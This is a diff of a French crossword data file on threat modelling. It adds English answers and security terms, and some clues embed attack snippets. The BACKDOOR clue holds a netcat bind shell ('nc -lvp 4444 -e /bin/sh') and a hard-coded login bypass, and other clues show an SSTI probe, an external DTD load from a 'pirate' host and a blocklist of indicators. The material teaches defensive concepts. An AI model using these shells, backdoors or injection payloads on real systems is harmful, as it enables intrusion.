@@ -4,7 +4,6 @@
   "title": "Modéliser les menaces",
   "branch": "docs/menaces",
   "seed": 1,
-  "dense": true,
   "mystery": {
     "answer": "STRIDE",
     "clue": "Méthode de Microsoft : six familles de menaces, une par lettre de son nom.",
@@ -12,112 +11,298 @@
   },
   "words": [
     {
-      "answer": "ATTAQUANT",
-      "clue": "Qui voudrait nuire, avec quels moyens et quelles motivations : on le décrit d'abord.",
-      "alt": ["Un adolescent curieux, un concurrent ou un État : ce profil change tout."],
-      "fact": "On modélise ses objectifs plutôt que ses outils, qui changent sans cesse."
-    },
-    {
-      "answer": "SURFACE",
-      "clue": "___ d'attaque : l'ensemble des points d'entrée d'un système.",
-      "alt": ["Chaque adresse d'API, champ de formulaire ou port ouvert l'agrandit."],
-      "fact": "Supprimer une fonction inutilisée la réduit sans rien coûter."
-    },
-    {
-      "answer": "ACTIF",
-      "clue": "Ce qui a de la valeur et mérite protection : données clients, clés, réputation.",
-      "alt": ["On commence par lister ces biens précieux avant de chercher les menaces."],
-      "fact": "Sans savoir ce qu'on protège, on ne sait pas combien dépenser pour le protéger."
-    },
-    {
-      "answer": "PERIMETRE",
-      "clue": "Ce qui est dans le champ de l'analyse, et ce qui n'y est pas.",
-      "alt": ["On fixe d'abord ce ___ : quelle appli, quels flux, quels utilisateurs."],
-      "fact": "La sécurité « de périmètre » seule ne suffit plus quand tout est dans le cloud."
-    },
-    {
-      "answer": "RISQUE",
-      "clue": "Probabilité d'une menace multipliée par la gravité de ses conséquences.",
-      "alt": ["On le classe pour décider quoi traiter en premier."],
-      "fact": "On peut le réduire, le transférer, l'éviter ou l'accepter, en le notant."
-    },
-    {
-      "answer": "IMPACT",
-      "clue": "Les dégâts si la menace se réalise : argent, données, image.",
-      "alt": ["La gravité des conséquences, l'un des deux axes de l'évaluation."],
-      "fact": "Une fuite de dix lignes et une fuite de dix millions n'ont pas le même."
-    },
-    {
-      "answer": "PARADE",
-      "clue": "Mesure prévue en face de chaque menace pour la réduire.",
-      "alt": ["Contre la menace « vol de session », on note cette contre-mesure."],
-      "fact": "Chaque menace retenue doit en avoir une, ou une acceptation écrite."
-    },
-    {
-      "answer": "VECTEUR",
-      "clue": "Chemin d'attaque : par où la menace passe, comme un e-mail ou une API publique.",
-      "alt": ["___ d'attaque : la voie utilisée pour atteindre la cible."],
-      "fact": "Le CVSS note aussi ce critère : réseau, local ou accès physique."
-    },
-    {
-      "answer": "KILLCHAIN",
-      "clue": "Les étapes d'une attaque, de la reconnaissance à l'action finale.",
-      "alt": ["Modèle de Lockheed Martin en sept maillons : casser un seul suffit à stopper l'attaque."],
-      "fact": "MITRE ATT&CK la détaille en centaines de techniques observées."
-    },
-    {
-      "answer": "ABUS",
-      "clue": "Cas d'___ : le scénario d'utilisation écrit du point de vue du fraudeur.",
-      "alt": ["« En tant que fraudeur, je veux rejouer un code promo » : un cas d'___."],
-      "fact": "Il complète les récits utilisateurs par leur version malveillante."
-    },
-    {
-      "answer": "RESIDUEL",
-      "clue": "Ce qui reste du danger une fois toutes les mesures en place.",
-      "alt": ["Ce qui demeure après traitement, et qu'on décide d'accepter en connaissance de cause."],
-      "fact": "Il doit être accepté par quelqu'un qui a l'autorité pour le faire."
-    },
-    {
       "answer": "DREAD",
       "clue": "Ancienne grille de Microsoft pour noter les menaces de 1 à 10 sur cinq critères.",
-      "alt": ["Dommages, reproductibilité, exploitabilité, utilisateurs touchés, découvrabilité."],
+      "alt": [
+        "Dommages, reproductibilité, exploitabilité, utilisateurs touchés, découvrabilité."
+      ],
       "fact": "Jugée trop subjective, elle a été abandonnée par Microsoft lui-même."
-    },
-    {
-      "answer": "PENTEST",
-      "clue": "Il vérifie en vrai les menaces imaginées sur le papier.",
-      "alt": ["Test d'intrusion, en un mot anglais."],
-      "fact": "Il se fait toujours avec un accord écrit et un périmètre défini."
-    },
-    {
-      "answer": "SSRF",
-      "clue": "Le serveur appelle une adresse interne fournie par un visiteur malveillant.",
-      "alt": ["Falsification de requête côté serveur, en sigle."],
-      "fact": "L'adresse 169.254.169.254 des clouds en est la cible favorite."
     },
     {
       "answer": "CSRF",
       "clue": "Un site tiers fait agir ton navigateur à ta place, avec ta session.",
-      "alt": ["Attaque qui fait envoyer une requête à ton navigateur depuis un site tiers."],
-      "fact": "Un formulaire caché sur un site piège suffit."
+      "alt": [
+        "Attaque qui fait envoyer une requête à ton navigateur depuis un site tiers."
+      ],
+      "fact": "Un formulaire caché sur un site piège suffit.",
+      "confusion": {
+        "with": "XSS",
+        "hint": "Ici, aucun script injecté : le navigateur envoie une requête avec tes cookies."
+      }
     },
     {
-      "answer": "ELEVATION",
-      "clue": "Le E du modèle : obtenir plus de droits que prévu.",
-      "alt": ["___ de privilèges : passer de simple utilisateur à administrateur."],
-      "fact": "Elle suit souvent une première intrusion modeste."
+      "answer": "PERIMETER",
+      "clue": "Ce qui est dans le champ de l'analyse, et ce qui n'y est pas.",
+      "alt": [
+        "On fixe d'abord ce ___ : quelle appli, quels flux, quels utilisateurs."
+      ],
+      "fact": "La sécurité « de périmètre » seule ne suffit plus quand tout est dans le cloud."
     },
     {
-      "answer": "USURPATION",
-      "clue": "Le S du modèle : se faire passer pour un autre.",
-      "alt": ["Spoofing, en français."],
-      "fact": "Une authentification forte en est la parade principale."
+      "answer": "ASSET",
+      "clue": "Ce qui a de la valeur et mérite protection : données clients, clés, réputation.",
+      "alt": [
+        "On commence par lister ces biens précieux avant de chercher les menaces."
+      ],
+      "fact": "Sans savoir ce qu'on protège, on ne sait pas combien dépenser pour le protéger."
     },
     {
-      "answer": "HMAC",
-      "clue": "Contre l'altération d'un message : une empreinte calculée avec une clé.",
-      "alt": ["Code d'authentification de message à clé."],
-      "fact": "Sans la clé, impossible de recalculer une empreinte valide."
+      "answer": "MITIGATION",
+      "clue": "Mesure prévue en face de chaque menace pour la réduire.",
+      "alt": [
+        "Contre la menace « vol de session », on note cette contre-mesure."
+      ],
+      "fact": "Chaque menace retenue doit en avoir une, ou une acceptation écrite."
+    },
+    {
+      "answer": "RESIDUAL",
+      "clue": "Ce qui reste du danger une fois toutes les mesures en place.",
+      "alt": [
+        "Ce qui demeure après traitement, et qu'on décide d'accepter en connaissance de cause."
+      ],
+      "fact": "Il doit être accepté par quelqu'un qui a l'autorité pour le faire."
+    },
+    {
+      "answer": "ATTACKER",
+      "clue": "Qui voudrait nuire, avec quels moyens et quelles motivations : on le décrit d'abord.",
+      "alt": [
+        "Un adolescent curieux, un concurrent ou un État : ce profil change tout."
+      ],
+      "fact": "On modélise ses objectifs plutôt que ses outils, qui changent sans cesse."
+    },
+    {
+      "answer": "HSTS",
+      "clue": "Navigateur : `NET::ERR_CERT` sans bouton « continuer » : quel en-tête l'interdit ?",
+      "alt": [
+        "`add_header Strict-Transport-Security \"max-age=300\";` active quoi ?"
+      ],
+      "fact": "Une erreur sur cet en-tête se paie longtemps : le navigateur garde la consigne."
+    },
+    {
+      "answer": "SBOM",
+      "clue": "`grype ___:app.spdx.json` cherche les failles à partir de cet inventaire.",
+      "alt": [
+        "Client public : « fournissez la liste des composants du logiciel livré »."
+      ],
+      "fact": "Les formats SPDX et CycloneDX permettent à des outils différents de le lire."
+    },
+    {
+      "answer": "ROOTKIT",
+      "clue": "`ps` ne montre rien, mais le noyau héberge un module qui cache des processus.",
+      "alt": [
+        "`rkhunter --check` cherche quel type de malware furtif ?"
+      ],
+      "fact": "Quand le noyau est compromis, les outils du système lui-même peuvent mentir."
+    },
+    {
+      "answer": "PLAYBOOK",
+      "clue": "`runbooks/ransomware.md : 1. isoler, 2. prévenir` : document appelé aussi ___.",
+      "alt": [
+        "Alerte reçue : l'astreinte ouvre la marche à suivre écrite à l'avance."
+      ],
+      "fact": "Le mot vient du football américain, où il rassemble les tactiques de l'équipe."
+    },
+    {
+      "answer": "PLACEHOLDER",
+      "clue": "`WHERE id = :id` : `:id` joue le rôle d'un ___ rempli à part.",
+      "alt": [
+        "`ps.setString(1, nom)` remplit le premier ___ de la requête."
+      ],
+      "fact": "Il ne fonctionne que pour des valeurs : un nom de table se contrôle par liste blanche."
+    },
+    {
+      "answer": "BACKUP",
+      "clue": "`0 2 * * * pg_dump app > /mnt/___/app.sql` : tâche de nuit.",
+      "alt": [
+        "`restic restore latest` : on repart d'un ___."
+      ],
+      "fact": "Une copie jamais restaurée n'est qu'une hypothèse : on teste la restauration."
+    },
+    {
+      "answer": "IAM",
+      "clue": "`aws ___ create-policy --policy-document file://p.json` gère les droits.",
+      "alt": [
+        "`AccessDenied: user/ci is not authorized` : quel service de droits consulter ?"
+      ],
+      "fact": "Un joker `\"Action\": \"*\"` posé pour dépanner reste souvent en place pendant des années."
+    },
+    {
+      "answer": "IOC",
+      "clue": "`203.0.113.7` et `evil.example` ajoutés à la liste de blocage : des ___.",
+      "alt": [
+        "Empreintes de fichiers malveillants partagées entre équipes, en sigle anglais."
+      ],
+      "fact": "Une adresse IP change vite ; les techniques de l'attaquant sont plus durables à détecter."
+    },
+    {
+      "answer": "OWASP",
+      "clue": "`___ dependency-check --scan .` : outil de quelle fondation ?",
+      "alt": [
+        "Projet ZAP, Top 10 et Cheat Sheets : quelle organisation les a lancés ?"
+      ],
+      "fact": "Son Top 10 change d'une édition à l'autre : le contrôle d'accès est passé en tête en 2021."
+    },
+    {
+      "answer": "LOGS",
+      "clue": "`journalctl -u nginx --since today` affiche quoi ?",
+      "alt": [
+        "`tail -f /var/log/auth.log` : on suit les ___ d'authentification."
+      ],
+      "fact": "Un mot de passe ou un jeton écrit dedans devient un secret copié partout."
+    },
+    {
+      "answer": "BACKDOOR",
+      "clue": "`if (user.equals(\"zz_dev\")) return true;` : quelle porte cachée ?",
+      "alt": [
+        "`nc -lvp 4444 -e /bin/sh` laissé par l'intrus au démarrage."
+      ],
+      "fact": "En 2024, une porte dérobée dans xz visait l'accès SSH de nombreux serveurs Linux."
+    },
+    {
+      "answer": "CLAIM",
+      "clue": "`payload.get(\"role\")` : chaque information du jeton est un ___.",
+      "alt": [
+        "`\"aud\": \"api-paiement\"` : une affirmation de ce genre s'appelle un ___."
+      ],
+      "fact": "Le mot signifie « affirmation » : sans signature vérifiée, elle ne vaut rien."
+    },
+    {
+      "answer": "STATE",
+      "clue": "`___=xyz` renvoyé à l'identique au callback OAuth : protège du CSRF.",
+      "alt": [
+        "Callback refusé : `invalid ___ parameter`, la valeur a changé en route."
+      ],
+      "fact": "Sans lui, un attaquant peut faire lier son propre compte à la session de la victime."
+    },
+    {
+      "answer": "SSH",
+      "clue": "`git@github.com: Permission denied (publickey)` : quel protocole ?",
+      "alt": [
+        "`PermitRootLogin no`, port 22 : quel protocole durcit-on ?"
+      ],
+      "fact": "Au premier contact, le client demande de vérifier l'empreinte du serveur, souvent acceptée sans lire."
+    },
+    {
+      "answer": "SCA",
+      "clue": "`dependency-check` compare les bibliothèques aux CVE : analyse dite ___.",
+      "alt": [
+        "`snyk test` sur le manifeste des dépendances : quel sigle d'analyse ?"
+      ],
+      "fact": "L'essentiel du code d'une application moderne vient souvent de bibliothèques tierces."
+    },
+    {
+      "answer": "HSM",
+      "clue": "`pkcs11-tool --module token.so` parle à quel matériel de clés ?",
+      "alt": [
+        "Boîtier certifié qui signe sans jamais laisser sortir la clé privée."
+      ],
+      "fact": "Certains effacent leurs clés s'ils détectent qu'on tente de les ouvrir."
+    },
+    {
+      "answer": "ROTATION",
+      "clue": "`vault write -f database/rotate-root/app` : quelle opération périodique ?",
+      "alt": [
+        "`aws secretsmanager rotate-secret` lance la ___ automatique du mot de passe."
+      ],
+      "fact": "Pour éviter la coupure, on accepte un moment l'ancienne et la nouvelle clé."
+    },
+    {
+      "answer": "CSP",
+      "clue": "Console : « Refused to load the script, violates directive » : quelle politique ?",
+      "alt": [
+        "`default-src 'self'` envoyé dans quel en-tête, en sigle ?"
+      ],
+      "fact": "Son mode Report-Only signale les violations sans rien bloquer, idéal pour débuter."
+    },
+    {
+      "answer": "SSTI",
+      "clue": "`render_template_string(\"Salut \" + nom)` en Flask : quelle faille ?",
+      "alt": [
+        "Un nom `${7*7}` devient `49` dans le mail généré : quel type d'injection ?"
+      ],
+      "fact": "Elle mène souvent à l'exécution de commandes, car le moteur accède aux objets du langage."
+    },
+    {
+      "answer": "DTD",
+      "clue": "`<!DOCTYPE r SYSTEM \"http://pirate/x.___\">` : le fichier de définition chargé.",
+      "alt": [
+        "Grammaire XML déclarant les entités, en sigle : on la désactive contre XXE."
+      ],
+      "fact": "Elle vient de SGML, l'ancêtre commun du HTML et du XML."
+    },
+    {
+      "answer": "ACTUATOR",
+      "clue": "`management.endpoints.web.exposure.include=*` : quel module Spring s'expose ?",
+      "alt": [
+        "`curl /___/env` renvoie la configuration de l'application à tout le monde."
+      ],
+      "fact": "Depuis Spring Boot 2, peu de ces points d'accès sont exposés par défaut sur le Web."
+    },
+    {
+      "answer": "CANARY",
+      "clue": "Fausse clé AWS posée dans un dépôt : son usage déclenche l'alerte. ___ token.",
+      "alt": [
+        "Déploiement `10 %` des serveurs d'abord : version ___."
+      ],
+      "fact": "Le nom vient des oiseaux que les mineurs emportaient pour détecter les gaz."
+    },
+    {
+      "answer": "MIRROR",
+      "clue": "`npm config set registry https://npm.interne/` pointe vers quelle copie ?",
+      "alt": [
+        "`pip install -i https://pypi.entreprise/simple` : on passe par un ___."
+      ],
+      "fact": "Une copie interne protège aussi des pannes et des suppressions dans le registre public."
+    },
+    {
+      "answer": "CVSS",
+      "clue": "`9.8 CRITICAL` à côté d'une CVE : quel barème, en sigle ?",
+      "alt": [
+        "`AV:N/PR:N/UI:N` : métriques de quel système de notation des failles ?"
+      ],
+      "fact": "La note mesure la gravité, pas la probabilité qu'on attaque réellement."
+    },
+    {
+      "answer": "OIDC",
+      "clue": "`scope=openid profile` renvoie un `id_token` : quelle couche sur OAuth ?",
+      "alt": [
+        "CI : `permissions: id-token: write` pour s'authentifier sans secret, via ___."
+      ],
+      "fact": "Il permet à une CI d'obtenir des accès cloud temporaires, sans clé stockée."
     }
+  ],
+  "layout": [
+    "4 8 across DREAD",
+    "0 6 down CSRF",
+    "8 9 across HSTS",
+    "8 12 down SBOM",
+    "13 5 across ROOTKIT",
+    "11 0 down PLAYBOOK",
+    "17 2 across PLACEHOLDER",
+    "15 0 across BACKUP",
+    "11 10 across IAM",
+    "0 4 across IOC",
+    "11 0 across PERIMETER",
+    "4 11 down ASSET",
+    "6 8 across OWASP",
+    "5 6 down MITIGATION",
+    "2 4 down RESIDUAL",
+    "9 4 across LOGS",
+    "0 8 down BACKDOOR",
+    "2 8 across CLAIM",
+    "0 10 down STATE",
+    "0 10 across SSH",
+    "1 6 across SCA",
+    "0 12 down HSM",
+    "11 8 down ROTATION",
+    "15 2 down CSP",
+    "8 10 down SSTI",
+    "15 7 across DTD",
+    "7 1 across ACTUATOR",
+    "7 2 down CANARY",
+    "2 1 across MIRROR",
+    "4 2 across CVSS",
+    "1 2 down OIDC",
+    "11 11 down ATTACKER"
   ]
 }
